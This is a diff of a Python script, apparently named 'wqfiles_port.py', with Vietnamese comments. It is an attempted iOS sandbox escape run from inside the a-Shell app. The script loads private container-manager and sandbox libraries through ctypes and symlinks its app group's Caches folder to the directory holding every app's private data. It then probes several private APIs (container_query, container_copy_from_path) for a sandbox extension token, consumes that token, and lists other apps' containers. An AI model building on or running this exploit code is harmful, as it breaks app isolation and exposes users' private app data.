@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-# wqfiles_port.py v4 — fix objc_msgSend, expanded scan, Obj-C class scan
+# wqfiles_port.py v5 — fallback container_copy_from_path, quét private frameworks, MCM classes
 import ctypes, os, sys, shutil, faulthandler
 faulthandler.enable()
 
@@ -12,162 +12,160 @@ def sysctl_str(name):
     libc.sysctlbyname(name.encode(), buf, ctypes.byref(size), None, 0)
     return buf.value.decode(errors="ignore")
 
+def try_load(paths, name):
+    for p in paths:
+        try:
+            lib = ctypes.CDLL(p)
+            print(f"[+] {name}: {p}")
+            return lib, p
+        except OSError:
+            pass
+    print(f"[!] Không nạp được {name}")
+    return None, None
+
+def find_symbol(libs, name):
+    for lib, path in libs:
+        try:
+            fn = getattr(lib, name)
+            return lib, fn, path
+        except AttributeError:
+            continue
+    return None, None, None
+
 def main():
     target = sys.argv[1] if len(sys.argv) > 1 else "/private/var/mobile/Containers/Data/Application"
-    print("=== WQFiles port v4 ===")
+    print("=== WQFiles port v5 ===")
     print(f"target: {target}")
     try:
         print(f"iOS: {sysctl_str('kern.osproductversion')} build {sysctl_str('kern.osversion')} {sysctl_str('hw.machine')}")
     except Exception as e:
         print(f"[!] sysctl: {e}")
 
-    cm = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
-    sb = ctypes.CDLL("/usr/lib/system/libsystem_sandbox.dylib")
-    cf = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
-    objc = ctypes.CDLL("/usr/lib/libobjc.A.dylib")
+    libs = []
+    cm, p = try_load([
+        "/usr/lib/system/libsystem_containermanager.dylib",
+        "/usr/lib/libsystem_containermanager.dylib",
+    ], "containermanager")
+    if cm: libs.append((cm, p))
+    sb, p = try_load([
+        "/usr/lib/system/libsystem_sandbox.dylib",
+        "/usr/lib/libsystem_sandbox.dylib",
+    ], "sandbox")
+    if sb: libs.append((sb, p))
+    cf, p = try_load(["/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation"], "CoreFoundation")
+    if cf: libs.append((cf, p))
+    objc, p = try_load(["/usr/lib/libobjc.A.dylib"], "libobjc")
+    if objc: libs.append((objc, p))
 
-    # --- Thư viện liên quan ---
-    print("\n[*] Thư viện liên quan:")
-    for d in ["/usr/lib", "/usr/lib/system", "/System/Library/PrivateFrameworks"]:
-        try:
-            for item in os.listdir(d):
-                if any(k in item.lower() for k in ["container", "sandbox", "mcm"]):
-                    print(f"  {d}/{item}")
-        except Exception:
-            pass
+    private_frameworks = [
+        "/System/Library/PrivateFrameworks/ContainerManagerCommon.framework/ContainerManagerCommon",
+        "/System/Library/PrivateFrameworks/ContainerManagerUser.framework/ContainerManagerUser",
+        "/System/Library/PrivateFrameworks/ContainerManagerSystem.framework/ContainerManagerSystem",
+        "/System/Library/PrivateFrameworks/MobileContainerManager.framework/MobileContainerManager",
+    ]
+    for fw in private_frameworks:
+        lib, pp = try_load([fw], os.path.basename(fw))
+        if lib: libs.append((lib, pp))
 
-    # --- Quét symbol mở rộng ---
-    print("\n[*] Quét symbol:")
-    cands = [
+    print("\n[*] Quét symbol quan trọng:")
+    wanted = [
         "container_query_create", "container_query_set_class",
         "container_query_set_group_identifiers", "container_query_set_part",
-        "container_query_set_identifier", "container_query_set_path",
         "container_query_set_transient", "container_query_get_single_result",
-        "container_query_free", "container_query_execute",
-        "container_query_result_get_sandbox_token",
-        "container_query_result_get_token",
-        "container_query_result_get_sandbox_extension",
-        "container_query_result_get_container",
-        "container_query_result_get_path", "container_query_result_get_identifier",
-        "container_query_result_get_error",
-        "container_copy_sandbox_token", "container_copy_path",
-        "container_get_path", "container_create", "container_copy",
-        "container_create_from_path", "container_copy_from_path",
-        "container_get", "container_get_from_path",
-        "container_sandbox_token",
-        "container_query_result_get_sandbox_extension_handle",
-        "container_query_result_copy_sandbox_token",
-        "container_query_copy_sandbox_token",
+        "container_query_free", "container_query_result_get_sandbox_token",
+        "container_copy_sandbox_token", "container_copy_from_path",
+        "container_copy_path", "container_get_path",
     ]
-    avail = {}
-    for name in cands:
-        try:
-            getattr(cm, name)
-            avail[name] = True
-            print(f"  YES {name}")
-        except AttributeError:
-            avail[name] = False
+    found = {}
+    for name in wanted:
+        lib, fn, path = find_symbol(libs, name)
+        if fn:
+            found[name] = (lib, fn, path)
+            print(f"  YES {name}  <- {os.path.basename(path)}")
+        else:
+            print(f"  NO  {name}")
 
-    # --- Prototype C ---
-    if avail.get("container_query_create"):
-        cm.container_query_create.restype = ctypes.c_void_p
-        cm.container_query_create.argtypes = []
-    if avail.get("container_query_set_class"):
-        cm.container_query_set_class.restype = None
-        cm.container_query_set_class.argtypes = [ctypes.c_void_p, ctypes.c_uint]
-    if avail.get("container_query_set_group_identifiers"):
-        cm.container_query_set_group_identifiers.restype = None
-        cm.container_query_set_group_identifiers.argtypes = [ctypes.c_void_p, ctypes.c_void_p]
-    if avail.get("container_query_get_single_result"):
-        cm.container_query_get_single_result.restype = ctypes.c_void_p
-        cm.container_query_get_single_result.argtypes = [ctypes.c_void_p]
-    if avail.get("container_query_free"):
-        cm.container_query_free.restype = None
-        cm.container_query_free.argtypes = [ctypes.c_void_p]
-    if avail.get("container_copy_sandbox_token"):
-        cm.container_copy_sandbox_token.restype = ctypes.c_char_p
-        cm.container_copy_sandbox_token.argtypes = [ctypes.c_void_p]
-    if avail.get("container_copy_path"):
-        cm.container_copy_path.restype = ctypes.c_char_p
-        cm.container_copy_path.argtypes = [ctypes.c_void_p]
+    # Prototypes
+    if "container_query_create" in found:
+        found["container_query_create"][1].restype = ctypes.c_void_p
+        found["container_query_create"][1].argtypes = []
+    if "container_query_set_class" in found:
+        found["container_query_set_class"][1].restype = None
+        found["container_query_set_class"][1].argtypes = [ctypes.c_void_p, ctypes.c_uint]
+    if "container_query_set_group_identifiers" in found:
+        found["container_query_set_group_identifiers"][1].restype = None
+        found["container_query_set_group_identifiers"][1].argtypes = [ctypes.c_void_p, ctypes.c_void_p]
+    if "container_query_set_part" in found:
+        found["container_query_set_part"][1].restype = None
+        found["container_query_set_part"][1].argtypes = [ctypes.c_void_p, ctypes.c_uint]
+    if "container_query_get_single_result" in found:
+        found["container_query_get_single_result"][1].restype = ctypes.c_void_p
+        found["container_query_get_single_result"][1].argtypes = [ctypes.c_void_p]
+    if "container_query_free" in found:
+        found["container_query_free"][1].restype = None
+        found["container_query_free"][1].argtypes = [ctypes.c_void_p]
+    if "container_query_result_get_sandbox_token" in found:
+        found["container_query_result_get_sandbox_token"][1].restype = ctypes.c_char_p
+        found["container_query_result_get_sandbox_token"][1].argtypes = [ctypes.c_void_p]
+    if "container_copy_sandbox_token" in found:
+        found["container_copy_sandbox_token"][1].restype = ctypes.c_char_p
+        found["container_copy_sandbox_token"][1].argtypes = [ctypes.c_void_p]
+    if "container_copy_from_path" in found:
+        found["container_copy_from_path"][1].restype = ctypes.c_void_p
+        found["container_copy_from_path"][1].argtypes = [ctypes.c_char_p]
+    if "container_get_path" in found:
+        found["container_get_path"][1].restype = ctypes.c_char_p
+        found["container_get_path"][1].argtypes = [ctypes.c_void_p]
+    if "container_copy_path" in found:
+        found["container_copy_path"][1].restype = ctypes.c_char_p
+        found["container_copy_path"][1].argtypes = [ctypes.c_void_p]
+
     sb.sandbox_extension_consume.restype = ctypes.c_int64
     sb.sandbox_extension_consume.argtypes = [ctypes.c_char_p]
 
-    # --- CF / ObjC ---
+    # CF / ObjC
     kCFStringEncodingUTF8 = 0x08000100
     cf.CFStringCreateWithCString.restype = ctypes.c_void_p
     cf.CFStringCreateWithCString.argtypes = [ctypes.c_void_p, ctypes.c_char_p, ctypes.c_uint32]
-
     objc.objc_getClass.restype = ctypes.c_void_p
     objc.objc_getClass.argtypes = [ctypes.c_char_p]
     objc.sel_registerName.restype = ctypes.c_void_p
     objc.sel_registerName.argtypes = [ctypes.c_char_p]
-
-    print("\n[*] Lấy objc_msgSend address...")
-    oms = objc.objc_msgSend
-    oms_addr = ctypes.cast(oms, ctypes.c_void_p).value
-    print(f"[+] objc_msgSend addr: {hex(oms_addr) if oms_addr else 'NULL'}")
-    if not oms_addr:
-        sys.exit(99)
-
+    oms_addr = ctypes.cast(objc.objc_msgSend, ctypes.c_void_p).value
     def msgSend(restype, *argtypes):
         return ctypes.CFUNCTYPE(restype, *argtypes)(oms_addr)
-
     msg_dm = msgSend(ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p)
     msg_c  = msgSend(ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p)
     msg_p  = msgSend(ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p)
     msg_u  = msgSend(ctypes.c_char_p, ctypes.c_void_p, ctypes.c_void_p)
-    print("[+] msgSend wrappers OK")
 
     def nsstring(s):
         return cf.CFStringCreateWithCString(None, s.encode(), kCFStringEncodingUTF8)
-
     def nsarray_one(obj):
         cls = objc.objc_getClass(b"NSArray")
-        sel = objc.sel_registerName(b"arrayWithObject:")
-        return msg_c(cls, sel, obj)
+        return msg_c(cls, objc.sel_registerName(b"arrayWithObject:"), obj)
 
     def group_container_via_foundation(group_id):
-        try:
-            cls = objc.objc_getClass(b"NSFileManager")
-            fm = msg_dm(cls, objc.sel_registerName(b"defaultManager"))
-            if not fm: return None
-            cfstr = nsstring(group_id)
-            url = msg_c(fm, objc.sel_registerName(b"containerURLForSecurityApplicationGroupIdentifier:"), cfstr)
-            if not url: return None
-            nsstr = msg_p(url, objc.sel_registerName(b"path"))
-            if not nsstr: return None
-            cpath = msg_u(nsstr, objc.sel_registerName(b"UTF8String"))
-            return cpath.decode() if cpath else None
-        except Exception as e:
-            print(f"[!] Foundation lỗi: {e}")
-            return None
+        cls = objc.objc_getClass(b"NSFileManager")
+        fm = msg_dm(cls, objc.sel_registerName(b"defaultManager"))
+        if not fm: return None
+        cfstr = nsstring(group_id)
+        url = msg_c(fm, objc.sel_registerName(b"containerURLForSecurityApplicationGroupIdentifier:"), cfstr)
+        if not url: return None
+        nsstr = msg_p(url, objc.sel_registerName(b"path"))
+        cpath = msg_u(nsstr, objc.sel_registerName(b"UTF8String"))
+        return cpath.decode() if cpath else None
 
-    # --- Tìm App Group ---
-    print("\n[*] Tìm App Group container:")
-    candidates_group = [
-        os.environ.get("WQFILES_GROUP"),
-        "group.AsheKube.a-Shell",
-        "group.AsheKube.app.a-Shell",
-        "group.app.a-Shell",
-        "group.a-Shell",
-    ]
-    group_id = group_container = None
-    for gid in [c for c in candidates_group if c]:
-        p = group_container_via_foundation(gid)
-        print(f"  {gid}: {p}")
-        if p:
-            group_id, group_container = gid, p
-            break
+    group_id = "group.AsheKube.a-Shell"
+    group_container = group_container_via_foundation(group_id)
     if not group_container:
         print("[!] Không lấy được App Group container")
         sys.exit(3)
-    print(f"[+] group_id: {group_id}")
     print(f"[+] group_container: {group_container}")
 
-    # --- Symlink Library/Caches ---
+    # Symlink
     caches = os.path.join(group_container, "Library", "Caches")
-    print(f"\n[*] Symlink: {caches} -> {target}")
+    print(f"\n[*] Symlink {caches} -> {target}")
     try:
         if os.path.islink(caches) or os.path.exists(caches):
             if os.path.isdir(caches) and not os.path.islink(caches):
@@ -182,105 +180,82 @@ def main():
 
     token = None
 
-    # --- Nhánh A: container_query ---
-    if avail.get("container_query_create"):
-        print("\n[*] Nhánh A: container_query")
-        query = cm.container_query_create()
-        print(f"  query: {query}")
+    # --- Nhánh A: container_query nếu có set_part + result_get_sandbox_token ---
+    if "container_query_create" in found and "container_query_set_part" in found and "container_query_result_get_sandbox_token" in found:
+        print("\n[*] Nhánh A: container_query (đầy đủ)")
+        query = found["container_query_create"][1]()
         if query:
             try:
-                cf_group = nsstring(group_id)
-                arr = nsarray_one(cf_group)
-                if avail.get("container_query_set_class"):
-                    cm.container_query_set_class(query, 7)
-                if avail.get("container_query_set_group_identifiers"):
-                    cm.container_query_set_group_identifiers(query, arr)
-                if avail.get("container_query_set_part"):
-                    cm.container_query_set_part(query, 3)
-
-                result = None
-                if avail.get("container_query_get_single_result"):
-                    result = cm.container_query_get_single_result(query)
-                    print(f"  result: {result}")
-
+                found["container_query_set_class"][1](query, 7)
+                found["container_query_set_group_identifiers"][1](query, nsarray_one(nsstring(group_id)))
+                found["container_query_set_part"][1](query, 3)
+                result = found["container_query_get_single_result"][1](query)
+                print(f"  result: {result}")
                 if result:
-                    for getter in ["container_query_result_get_sandbox_token",
-                                   "container_query_result_get_token",
-                                   "container_query_result_get_sandbox_extension",
-                                   "container_query_result_get_sandbox_extension_handle"]:
-                        if avail.get(getter):
-                            fn = getattr(cm, getter)
-                            fn.restype = ctypes.c_char_p
-                            fn.argtypes = [ctypes.c_void_p]
-                            try:
-                                v = fn(result)
-                                print(f"  {getter}: {v}")
-                                if v and isinstance(v, bytes):
-                                    token = v
-                                    break
-                            except Exception as e:
-                                print(f"  {getter} lỗi: {e}")
-
-                    if not token and avail.get("container_copy_sandbox_token"):
-                        try:
-                            tok = cm.container_copy_sandbox_token(result)
-                            print(f"  container_copy_sandbox_token(result): {tok}")
-                            if tok: token = tok
-                        except Exception as e:
-                            print(f"  container_copy_sandbox_token(result) lỗi: {e}")
-
-                    if avail.get("container_copy_path"):
-                        try:
-                            p = cm.container_copy_path(result)
-                            print(f"  container_copy_path(result): {p}")
-                        except Exception as e:
-                            print(f"  container_copy_path(result) lỗi: {e}")
+                    tok = found["container_query_result_get_sandbox_token"][1](result)
+                    print(f"  token: {tok}")
+                    if tok: token = tok
             finally:
-                if avail.get("container_query_free"):
-                    cm.container_query_free(query)
+                found["container_query_free"][1](query)
 
-    # --- Nhánh B: container_create(path) ---
-    if not token and avail.get("container_create") and avail.get("container_copy_sandbox_token"):
-        print("\n[*] Nhánh B: container_create(path)")
-        cm.container_create.restype = ctypes.c_void_p
-        cm.container_create.argtypes = [ctypes.c_char_p]
-        try:
-            c = cm.container_create(caches.encode())
-            print(f"  container: {c}")
-            if c:
-                tok = cm.container_copy_sandbox_token(c)
-                print(f"  token: {tok}")
-                if tok: token = tok
-        except Exception as e:
-            print(f"  container_create lỗi: {e}")
+    # --- Nhánh D: container_copy_from_path ---
+    if not token and "container_copy_from_path" in found and "container_copy_sandbox_token" in found:
+        print("\n[*] Nhánh D: container_copy_from_path -> copy_sandbox_token")
+        copy_from = found["container_copy_from_path"][1]
+        copy_tok = found["container_copy_sandbox_token"][1]
+        get_path = found["container_get_path"][1] if "container_get_path" in found else None
+        copy_path = found["container_copy_path"][1] if "container_copy_path" in found else None
 
-    # --- Nhánh C: container_copy(path) ---
-    if not token and avail.get("container_copy") and avail.get("container_copy_sandbox_token"):
-        print("\n[*] Nhánh C: container_copy(path)")
-        cm.container_copy.restype = ctypes.c_void_p
-        cm.container_copy.argtypes = [ctypes.c_char_p]
-        try:
-            c = cm.container_copy(caches.encode())
-            print(f"  container: {c}")
-            if c:
-                tok = cm.container_copy_sandbox_token(c)
-                print(f"  token: {tok}")
-                if tok: token = tok
-        except Exception as e:
-            print(f"  container_copy lỗi: {e}")
+        test_paths = [
+            ("caches_symlink", caches),
+            ("target", target),
+            ("group_container", group_container),
+            ("group_library", os.path.join(group_container, "Library")),
+        ]
+        for label, pth in test_paths:
+            print(f"\n  -- {label}: {pth}")
+            try:
+                c = copy_from(pth.encode())
+                print(f"     container: {c}")
+                if not c:
+                    continue
+                if get_path:
+                    gp = get_path(c)
+                    print(f"     get_path: {gp}")
+                if copy_path:
+                    cp = copy_path(c)
+                    print(f"     copy_path: {cp}")
+                tok = copy_tok(c)
+                print(f"     token: {tok[:60] if tok else None}")
+                if tok:
+                    token = tok
+                    break
+            except Exception as e:
+                print(f"     lỗi: {e}")
 
     # --- Consume token ---
+    handle = -1
     if token:
-        print(f"\n[+] Token: {token[:48]!r}...")
+        print(f"\n[+] Token: {token[:60]!r}...")
         handle = sb.sandbox_extension_consume(token)
         print(f"[+] handle: {handle}")
         if handle < 0:
             print("[!] consume thất bại")
     else:
-        print("\n[!] Không lấy được token qua nhánh nào")
+        print("\n[!] Không lấy được token")
 
-    # --- Obj-C class scan (tìm MCM* / container*) ---
-    print("\n[*] Quét Obj-C class họ MCM/container/sandbox:")
+    # --- Test truy cập ---
+    print(f"\n[*] Kiểm tra truy cập: {target}")
+    try:
+        items = os.listdir(target)
+        print(f"[+] THÀNH CÔNG: {len(items)} mục")
+        for it in items[:10]:
+            print(f"  {it}")
+    except Exception as e:
+        print(f"[!] Không truy cập được: {e}")
+
+    # --- Quét Obj-C class prefix MCM ---
+    print("\n[*] Obj-C class prefix MCM:")
     try:
         objc.objc_getClassList.restype = ctypes.c_int
         objc.objc_getClassList.argtypes = [ctypes.c_void_p, ctypes.c_int]
@@ -289,29 +264,18 @@ def main():
         count = objc.objc_getClassList(None, 0)
         buf = (ctypes.c_void_p * count)()
         objc.objc_getClassList(buf, count)
-        matched = []
+        mcm = []
         for i in range(count):
-            cls = buf[i]
-            nm = class_getName(cls)
+            nm = class_getName(buf[i])
             if nm:
                 n = nm.decode(errors="ignore")
-                if any(k in n.lower() for k in ["mcm", "container", "sandbox"]):
-                    matched.append(n)
-        print(f"[+] {len(matched)} class khớp:")
-        for n in matched[:80]:
+                if n.startswith("MCM") or "MCM" in n:
+                    mcm.append(n)
+        print(f"[+] {len(mcm)} class:")
+        for n in mcm[:120]:
             print(f"  {n}")
     except Exception as e:
         print(f"[!] class scan lỗi: {e}")
-
-    # --- Test truy cập ---
-    print(f"\n[*] Kiểm tra {target}")
-    try:
-        items = os.listdir(target)
-        print(f"[+] THÀNH CÔNG: {len(items)} mục")
-        for it in items[:5]:
-            print(f"  {it}")
-    except Exception as e:
-        print(f"[!] Không truy cập được: {e}")
 
 if __name__ == "__main__":
     main()
